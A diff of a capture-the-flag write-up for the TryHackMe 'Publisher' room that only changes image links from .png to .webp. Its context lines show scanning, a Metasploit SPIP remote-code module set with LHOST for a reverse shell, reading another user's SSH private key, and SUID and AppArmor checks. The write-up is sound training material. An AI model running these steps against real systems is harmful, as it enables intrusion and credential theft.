@@ -25,7 +25,7 @@ nmap -T4 -p- 10.48.188.166
 sudo nmap -sCV -p 22,80 10.48.188.166
 ```
 
-![Nmap Output](./img/thm-publisher/Nmap-output.png)
+![Nmap Output](./img/thm-publisher/Nmap-output.webp)
 
 From the scan result, I noticed that:
 
@@ -34,7 +34,7 @@ From the scan result, I noticed that:
 
 As usual, I browsed the site first.
 
-![Publisher: Website](./img/thm-publisher/web.png)
+![Publisher: Website](./img/thm-publisher/web.webp)
 
 There was nothing interesting on the main page, and I didn’t find anything useful in the page source either.
 
@@ -60,7 +60,7 @@ spip
 
 I accessed `/spip`.
 
-![Publisher: Website /spip](./img/thm-publisher/web-spip.png)
+![Publisher: Website /spip](./img/thm-publisher/web-spip.webp)
 
 Nothing interesting here as well.
 
@@ -102,7 +102,7 @@ search spip
 use exploit/multi/http/spip_rce_form
 ```
 
-![SPIP_RCE_form Options](./img/thm-publisher/spip-msfconsole.png)
+![SPIP_RCE_form Options](./img/thm-publisher/spip-msfconsole.webp)
 
 I set the required options:
 
@@ -113,7 +113,7 @@ set LHOST 192.168.223.226
 run
 ```
 
-![Rev Shell](./img/thm-publisher/rev-shell.png)
+![Rev Shell](./img/thm-publisher/rev-shell.webp)
 
 And I received a shell.
 
@@ -130,7 +130,7 @@ ls -al
 cat user.txt
 ```
 
-![User Flag](./img/thm-publisher/user-flag.png)
+![User Flag](./img/thm-publisher/user-flag.webp)
 
 I also confirmed that 'think' is a valid user by checking `/etc/passwd`.
 
@@ -141,7 +141,7 @@ cd .ssh
 cat id_rsa
 ```
 
-![id_rsa](./img/thm-publisher/id-rsa.png)
+![id_rsa](./img/thm-publisher/id-rsa.webp)
 
 I copied the key to my local machine, changed its permission and logged in via SSH.
 
@@ -160,7 +160,7 @@ After loggin in as 'think', I performed my usual privesc checklist.
 
 I checked for SUID binaries:
 
-![SUID Results](./img/thm-publisher/suid.png)
+![SUID Results](./img/thm-publisher/suid.webp)
 
 I discovered a custom binary which is `run_container`.
 
@@ -225,7 +225,7 @@ cd /etc/apparmor.d
 ls -al
 ```
 
-![AppArmor](./img/thm-publisher/apparmor.png)
+![AppArmor](./img/thm-publisher/apparmor.webp)
 
 `usr.sbin.ash` is there, so I read it.
 
@@ -295,7 +295,7 @@ cd /root
 cat root.txt
 ```
 
-![Root Flag](./img/thm-publisher/root-flag.png)
+![Root Flag](./img/thm-publisher/root-flag.webp)
 
 Bomba! Settleee.
 
